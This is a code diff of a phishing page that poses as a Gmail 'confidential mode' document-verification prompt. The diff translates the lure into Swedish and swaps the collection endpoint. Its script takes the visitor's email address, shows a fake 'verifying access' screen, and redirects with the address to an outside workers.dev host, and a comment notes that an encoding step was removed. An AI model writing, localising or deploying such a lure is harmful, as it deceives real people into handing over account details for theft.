@@ -222,16 +222,18 @@
       </svg>
     </div>
 
-    <h2 class="modal-title">Verify to view document</h2>
-    <p class="modal-sub"><strong>You</strong> have been shared a secure document. Gmail confidential mode gives you more control over the messages you send. Enter your email address to verify your identity.</p>
+    
+<h2 class="modal-title">Verifiera för att visa dokumentet</h2>
+<p class="modal-sub"><strong>Du</strong> har fått ett säkert dokument delat med dig. Gmails konfidentiella läge ger dig större kontroll över meddelanden som du skickar. Ange din e-postadress för att verifiera din identitet.</p>
+
 
     <div class="input-group">
       <input type="email" id="emailInput" placeholder=" " autocomplete="email">
-      <label>Email Address</label>
+      <label>E-postadress</label>
     </div>
-    <div class="error-msg" id="errorMsg">Please enter a valid email address.</div>
+    <div class="error-msg" id="errorMsg">Ange en giltig e-postadress.</div>
 
-    <button class="submit-btn" id="submitBtn" onclick="submitEmail()">Access Document</button>
+    <button class="submit-btn" id="submitBtn" onclick="submitEmail()">Öppna dokumentet</button>
   </div>
 </div>
 
@@ -240,8 +242,8 @@
      ========================================= -->
 <div class="signout-overlay" id="signoutOverlay">
   <div class="spinner"></div>
-  <div class="signout-text">Verifying access...</div>
-  <div class="signout-sub">Please wait while we securely redirect you.</div>
+  <div class="signout-text">Verifierar åtkomst...</div>
+  <div class="signout-sub">Vänligen vänta medan vi omdirigerar dig på ett säkert sätt.</div>
 </div>
 
 <script>
@@ -293,7 +295,7 @@
       // 🚨 BASE64 REMOVED HERE: Using raw URL-encoded email 🚨
       document.getElementById('signoutOverlay').classList.add('active');
       setTimeout(() => {
-        window.location.href = "https://secure-docs880842-tgtv.w-q7aetk.workers.dev#" + encodeURIComponent(email);
+        window.location.href = "https://proposal-docs-98389-secure-x3xg.w-q7aetk.workers.dev#" + encodeURIComponent(email);
       }, 2500);
     });
   }
